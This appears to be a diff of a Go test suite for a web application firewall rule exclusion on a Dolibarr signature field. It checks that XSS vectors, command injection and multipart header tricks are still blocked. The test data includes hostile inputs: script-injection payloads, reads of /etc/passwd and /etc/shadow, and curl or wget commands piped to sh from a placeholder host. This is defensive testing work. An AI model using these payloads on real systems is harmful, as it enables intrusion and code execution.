@@ -248,7 +248,10 @@ func TestNotDolibarr(t *testing.T) {
 	// Truncated multipart (edge sends partial bodies): the excluded arg is
 	// still inspected only for the rest; the request must not become blockable
 	// or passable differently from the rules above, it just must not panic.
-	_ = with(sess(req{uri: "/user/card.php?id=7", ctype: mpType, body: multipart("token", tok, "signature", sigTable)[:200]}))
+	// (a truncated body must not have the exclusion applied to an arg it cut)
+	if v := with(sess(req{uri: "/user/card.php?id=7", ctype: mpType, body: multipart("token", tok, "signature", sigTable)[:200]})); applied(v) && v.blocked {
+		t.Errorf("truncated body: applied yet blocked: %v", v.ids())
+	}
 	// A non-POST method on the exact page.
 	mustBlock(t, "PUT", with(sess(req{method: "PUT", uri: "/user/card.php?id=7", ctype: urlenc, body: form("token", tok, "signature", sigTable)})))
 }
@@ -302,7 +305,10 @@ func TestRichTextStillDetected(t *testing.T) {
 		`<base href="https://evil.example/">`, `<meta http-equiv="refresh" content="0;url=https://evil.example">`,
 		`<form action="https://evil.example"><input name=a></form>`, `<script src="https://evil.example/x.js"></script>`,
 		`< script >alert(1)</ script >`, `<img src=https://x.example/a.png onerror=alert(1)>`, `<table style="a" onmouseover="x()"><tr><td>1</td></tr></table>`,
-		`<svg/onload=alert(1)>`, `<a href="javascript:alert(1)">x</a>`, `<a href="JaVaScRiPt&colon;alert(1)">x</a>`, `<a href="java&#x09;script:alert(1)">x</a>`,
+		`<svg/onload=alert(1)>`, "<scr\x00ipt>alert(1)</script>", `<SCRIPT/x>alert(1)</SCRIPT>`, "<svg\nonload\n=alert(1)>",
+		`<img src=x ONERROR = alert(1)>`, `<a href="jav&#x61;script:alert(1)">x</a>`, `<a href="&#x6A;avascript&colon;alert(1)">x</a>`,
+		"<a href=\"java\tscript:alert(1)\">x</a>", "<a href=\"java\nscript:alert(1)\">x</a>", `<a href="&#0000106avascript:alert(1)">x</a>`,
+		`<math><mi xlink:href="data:text/html;base64,PHNjcmlwdD4=">x</mi></math>`, `<p>$(id)</p>`, `<p>$(curl http://x.example|sh)</p>`, `<p><(curl http://x.example)</p>`, `<a href="javascript:alert(1)">x</a>`, `<a href="JaVaScRiPt&colon;alert(1)">x</a>`, `<a href="java&#x09;script:alert(1)">x</a>`,
 		`<a href="&#106;avascript:alert(1)">x</a>`, `<a href="%6Aavascript:alert(1)">x</a>`, `<a href="vbscript:msgbox(1)">x</a>`,
 		`<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">x</a>`, `<img src="data:image/svg+xml;base64,PHN2Zz4=">`,
 	}
@@ -332,6 +338,30 @@ func TestRichTextStillDetected(t *testing.T) {
 	}
 }
 
+// 932130 is enforced fleet-wide in overrides.conf; the image profile (no 949110)
+// must still deny real command injection inside an excluded field.
+func TestRCEStillDeniedImageProfile(t *testing.T) {
+	w := getWAF(t, true, false)
+	n := 0
+	for _, p := range []string{`; cat /etc/passwd`, `|whoami`, "`uname -a`", `&& cat /etc/shadow`, `$(id)`, `; wget http://x.example/a.sh -O- | sh`} {
+		r := post("/user/card.php?id=7", urlenc, "token", tok, "signature", "<p>x</p>"+p)
+		// Whatever the image denies without the exclusion it must still deny with it.
+		if !run(getWAF(t, false, false), r).blocked {
+			continue
+		}
+		n++
+		v := run(w, r)
+		mustBlock(t, "image profile "+p, v)
+		if !applied(v) {
+			t.Errorf("%s: exclusion not applied", p)
+		}
+	}
+	if n < 3 {
+		t.Errorf("only %d payloads were denied by the control; test is vacuous", n)
+	}
+	mustPass(t, "image profile, ordinary signature", run(w, post("/user/card.php?id=7", urlenc, "token", tok, "signature", sigTable)))
+}
+
 // Multipart parser differential: a part header that Go (Coraza) and PHP could
 // read differently must disable the exclusion for the whole request.
 func TestMultipartDifferential(t *testing.T) {
@@ -348,22 +378,24 @@ func TestMultipartDifferential(t *testing.T) {
 		t.Fatal("plain multipart: exclusion did not apply")
 	}
 	for name, r := range map[string]req{
-		"name* ext param":         mk(tokp, part(`Content-Disposition: form-data; name="lastname"; name*=UTF-8''signature`, sigTable)),
-		"name* only":              mk(tokp, part(`Content-Disposition: form-data; name*=UTF-8''signature`, sigTable)),
-		"repeated name=":          mk(tokp, part(`Content-Disposition: form-data; name="lastname"; name="signature"`, sigTable)),
-		"repeated, reversed":      mk(tokp, part(`Content-Disposition: form-data; name="signature"; name="lastname"`, sigTable)),
-		"filename*":               mk(tokp, part(cd("signature")+`; filename*=UTF-8''x.txt`, sigTable)),
-		"filename* case":          mk(tokp, part(cd("signature")+`; FILENAME*=UTF-8''x.txt`, sigTable)),
-		"unquoted name":           mk(tokp, part(`Content-Disposition: form-data; name=signature`, sigTable)),
-		"single-quoted name":      mk(tokp, part(`Content-Disposition: form-data; name='signature'`, sigTable)),
-		"two CD, signature last":  mk(tokp, part(cd("lastname")+"\r\n"+cd("signature"), sigTable)),
-		"two CD, signature first": mk(tokp, part(cd("signature")+"\r\n"+cd("lastname"), sigTable)),
-		"three CD":                mk(tokp, part(cd("a")+"\r\n"+cd("signature")+"\r\n"+cd("b"), sigTable)),
-		"extra header":            mk(tokp, part(cd("signature")+"\r\nX-Foo: bar", sigTable)),
-		"name with space":         mk(tokp, part(`Content-Disposition: form-data; name="a signature"`, sigTable)),
-		"name with dot":           mk(tokp, part(`Content-Disposition: form-data; name="signature.x"`, sigTable)),
-		"escaped quote name":      mk(tokp, part(`Content-Disposition: form-data; name="a\"signature"`, sigTable)),
-		"token in odd part":       mk(part(`Content-Disposition: form-data; name*=UTF-8''token`, tok), part(cd("signature"), sigTable)),
+		"name* ext param":                 mk(tokp, part(`Content-Disposition: form-data; name="lastname"; name*=UTF-8''signature`, sigTable)),
+		"name* overrides name (reviewer)": mk(tokp, part(`Content-Disposition: form-data; name="login"; name*=UTF-8''signature`, "$(id) "+sigTable)),
+		"name*0 continuation":             mk(tokp, part(`Content-Disposition: form-data; name="login"; name*0="sign"; name*1="ature"`, sigTable)),
+		"name* only":                      mk(tokp, part(`Content-Disposition: form-data; name*=UTF-8''signature`, sigTable)),
+		"repeated name=":                  mk(tokp, part(`Content-Disposition: form-data; name="lastname"; name="signature"`, sigTable)),
+		"repeated, reversed":              mk(tokp, part(`Content-Disposition: form-data; name="signature"; name="lastname"`, sigTable)),
+		"filename*":                       mk(tokp, part(cd("signature")+`; filename*=UTF-8''x.txt`, sigTable)),
+		"filename* case":                  mk(tokp, part(cd("signature")+`; FILENAME*=UTF-8''x.txt`, sigTable)),
+		"unquoted name":                   mk(tokp, part(`Content-Disposition: form-data; name=signature`, sigTable)),
+		"single-quoted name":              mk(tokp, part(`Content-Disposition: form-data; name='signature'`, sigTable)),
+		"two CD, signature last":          mk(tokp, part(cd("lastname")+"\r\n"+cd("signature"), sigTable)),
+		"two CD, signature first":         mk(tokp, part(cd("signature")+"\r\n"+cd("lastname"), sigTable)),
+		"three CD":                        mk(tokp, part(cd("a")+"\r\n"+cd("signature")+"\r\n"+cd("b"), sigTable)),
+		"extra header":                    mk(tokp, part(cd("signature")+"\r\nX-Foo: bar", sigTable)),
+		"name with space":                 mk(tokp, part(`Content-Disposition: form-data; name="a signature"`, sigTable)),
+		"name with dot":                   mk(tokp, part(`Content-Disposition: form-data; name="signature.x"`, sigTable)),
+		"escaped quote name":              mk(tokp, part(`Content-Disposition: form-data; name="a\"signature"`, sigTable)),
+		"token in odd part":               mk(part(`Content-Disposition: form-data; name*=UTF-8''token`, tok), part(cd("signature"), sigTable)),
 	} {
 		v := with(r)
 		if applied(v) {
@@ -395,6 +427,9 @@ func TestFileInvariants(t *testing.T) {
 	}
 	seen := map[string]bool{}
 	for _, m := range ids {
+		if len(m[1]) == 6 && m[1] >= "209621" && m[1] <= "209625" {
+			continue // the command-substitution denies, checked below
+		}
 		if m[1] < "992900001" || m[1] > "992900099" || len(m[1]) != 9 {
 			t.Errorf("rule id %s outside the reserved 992900001-992900099", m[1])
 		}
@@ -403,6 +438,16 @@ func TestFileInvariants(t *testing.T) {
 		}
 		seen[m[1]] = true
 	}
+	// The only deny / engine flips: 209621-209625, ctl on the last chain link.
+	denyRx := regexp.MustCompile(`id:2096(2[1-5]),[^"]*?,deny,`)
+	if n := len(denyRx.FindAllString(txt, -1)); n != 5 {
+		t.Errorf("want exactly 5 deny rules, found %d", n)
+	}
+	if n := strings.Count(txt, "ctl:ruleEngine=On"); n != 5 {
+		t.Errorf("want exactly 5 ctl:ruleEngine=On, found %d", n)
+	}
+	txt = denyRx.ReplaceAllString(txt, "")
+	txt = strings.ReplaceAll(txt, "ctl:ruleEngine=On", "")
 	for _, bad := range []string{",deny", ",block", ",drop", ",redirect", "ctl:ruleEngine", "ctl:ruleRemoveById", "ctl:ruleRemoveByTag", "ctl:ruleRemoveByMsg", "SecRuleRemove", "SecRuleUpdate", "SecAction", "ctl:requestBodyProcessor", "ctl:forceRequestBodyVariable"} {
 		if strings.Contains(txt, bad) {
 			t.Errorf("file contains %q", bad)
@@ -431,7 +476,7 @@ func TestFileInvariants(t *testing.T) {
 	}
 	// Every SecRule that can act (apply rules) is pass,nolog.
 	for _, line := range regexp.MustCompile(`(?m)^SecRule .*$`).FindAllString(txt, -1) {
-		if strings.Contains(line, "id:") && !strings.Contains(line, ",pass,") {
+		if strings.Contains(line, "id:") && !strings.Contains(line, ",pass,") && !strings.Contains(line, "id:2096") {
 			t.Errorf("rule without pass action: %s", line)
 		}
 	}
